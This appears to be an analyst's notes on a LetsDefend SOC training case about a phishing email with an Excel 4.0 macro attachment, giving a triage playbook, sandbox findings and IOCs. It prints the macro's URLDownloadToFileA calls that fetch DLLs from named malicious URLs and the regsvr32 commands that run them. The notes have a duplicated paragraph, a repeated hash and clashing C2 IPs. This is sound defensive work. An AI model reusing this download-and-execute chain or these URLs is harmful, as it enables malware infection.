@@ -1,0 +1,131 @@
+1-    🔗93 - SOC146 - Phishing Mail Detected - Excel 4.0 Macros
+
+description : lars works at letsdefend company and revivie and Email as Below with Attachment (malicious) after anaylsis you will see:
+From: trenton@tritowncomputers.com
+To: lars@letsdefend.io
+Subject: RE: Meeting Notes
+Date: Jun, 13, 2021, 02:11 PM
+Action: Action
+
+Hello! Please inspect your docs as one document that you can find through the attachment.
+
+Attachments
+11f44531fb088d31307d87b01e8eabff
+
+Password: infected
+
+we got an alert and here is the details : 
+EventID :  93
+Event Time : Jun, 13, 2021, 02:13 PM
+Rule :  SOC146 - Phishing Mail Detected - Excel 4.0 Macros
+Level :  Security Analyst
+SMTP Address : 24.213.228.54
+Source Address : trenton@tritowncomputers.com
+Destination Address :  lars@letsdefend.io
+E-mail Subject :  RE: Meeting Notes
+Device Action : Allowed
+
+-Open Case :
+ Incident Details
+Incident Name:	EventID: 93 - [SOC146 - Phishing Mail Detected - Excel 4.0 Macros]
+Description:	EventID: 93
+Incident Type:	Exchange
+Created Date:	Jan, 11, 2026, 09:53 AM
+
+let's create our playbook :
+Parse Email (Triaige the email)
+Before starting the analysis, information about the incoming email should be obtained as below :
+
+    When was it sent?                          Jun, 13, 2021, 02:11 PM
+    What is the email's SMTP address?   	SMTP Address : 24.213.228.54
+    What is the sender address?			trenton@tritowncomputers.com
+    What is the recipient address?		lars@letsdefend.io
+    Is the mail content suspicious?		Yes
+    Are there any attachment?			Yes	
+    C2 Server : 188.213.19.81  , 192.232.219.67
+    Victim IP : 172.16.17.57
+    Are there attachments or URLs in the email?  Yes
+    Analyze Url/Attachment : Analyze Url/Attachment in 3rd party sandboxes
+    You can use the free products/services below :
+    AnyRun
+    VirusTotal
+    URLHouse
+    URLScan
+    HybridAnalysis
+
+    Check If Mail Delivered to User? by looking at the "device action" part of the alert details.  : Yes
+    if Yes : Delete Email From Recipient!
+    if No  : check SMG and scoping and delete it 
+
+
+    Check If Someone Opened the Malicios File/URL? Log Management" page and check if the c2 address accessed  يعني المفروض نعمل تحليل للملف ونجيب ال C2 server
+
+Here we want to explain what happen at :
+  1-Endpoint-level : 
+  the user lars opened the email and the email has one xls file with two dll
+  i opened the file in Anyrun sandbox and found some impotant artifacts :
+   Unusual execution from MS Office  : after execute the excel file there are two process lunched 
+  1-    image:  C:\Windows\System32\regsvr32.exe   as parent process and child process cmdline: regsvr32 -s ..\iroto.dll  and regsvr32 -s ..\iroto1.dll
+  then
+  2- Calls Win API functions (MACROS) :0xLL, "URLMon", "URLDownloadToFileA", "JJCCBB", 0x0, "https://nws.visionconsulting.ro/N1G1KCXA/dot.html", "..\iroto.dll", 0x0, 0x0
+    and 0xLL, "URLMon", "URLDownloadToFileA", "JJCCBB", 0x0, "https://royalpalm.sparkblue.lk/vCNhYrq3Yg8/dot.html", "..\iroto1.dll", 0x0, 0x0
+    and C:\WINDOWS\splwow64.exe 8192       
+    What exactly is splwow64.exe?
+
+🔹 It's a genuine Windows system file.
+
+🔹 Its name is: Print Filter Pipeline Host.
+🔹 Its normal function is: Converting print jobs from 32-bit to 64-bit.
+📌 Normally: It runs only during printing.
+The parent process is:
+spoolsv.exe
+Or an application that prints.
+Why is its appearance here suspicious?
+
+Because your scenario is:
+❌ No printing.
+❌ The original parent is EXCEL.EXE (Macro).
+❌ In the context of downloading a DLL from the internet:
+➡️ This is called:  Living Off The Land Binary (LOLBIN) Abuse
+
+
+
+  what happened here :
+  first : regsvr32 (Register Server) is a command-line utility in Windows that registers and unregisters Dynamic Link Libraries (DLLs) and ActiveX controls,
+  making their functions available to the operating system by writing entries into the Windows Registry, typically by calling the DllRegisterServer function within the file.
+  It's used for installing components or troubleshooting issues when programs need specific registered files, but it's also a target for malware, which abuses it to run malicious code
+
+  regsvr32 (Register Server) is a command-line utility in Windows that registers and unregisters Dynamic Link Libraries (DLLs) and ActiveX controls,
+  making their functions available to the operating system by writing entries into the Windows Registry, typically by calling the DllRegisterServer function within the file.
+  It's used for installing components or troubleshooting issues when programs need specific registered files, but it's also a target for malware, which abuses it to run malicious code
+  This line states that the program: calls functions from the Windows API, specifically from a library called URLMon.dll. The function used is: URLDownloadToFileA 📌
+This is a standard Windows function; its purpose is to download a file from the internet and save it to the device.
+
+  Here IOCs: 
+  C2-Severs : https://nws.visionconsulting.ro/N1G1KCXA/dot.html
+              https://royalpalm.sparkblue.lk/vCNhYrq3Yg8/dot.html
+ 
+  IP-Address:   188.209.214.83 , 192.232.219.67 , 	52.123.128.14 , 88.221.169.173 , 
+52.109.28.47
+
+  Files IOCs : 
+      1- iroto1.dll : e05c717b43f7e204f315eb8c298f9715791385516335acd8f20ec9e26c3e9b0b 
+      2- iroto1.dll : e05c717b43f7e204f315eb8c298f9715791385516335acd8f20ec9e26c3e9b0b
+      3- research-1646684671.xls  : 1df68d55968bb9d2db4d0d18155188a03a442850ff543c8595166ac6987df820
+
+Let's check if someone opened the link : طبعا احنا بنستخدم  letsdefened platform 
+  go to endpoint : search for Lars IP Address: 172.16.17.57
+  check terminal history for any suspicious commands and time-stamp is the key to detect C2-Server 
+  Here the Time of excution of command is : 13.06.2021 14:21   then you go to network connection : 192.232.219.67, 188.213.19.81 of C2-Server
+  
+
+  2-Network-Level :  192.232.219.67, 188.213.19.81 of C2-Server and Allowed and use GET method 
+  3-IR  see chatgpt شرح سلوك مشبوه
+  
+
+
+
+
+
+
+
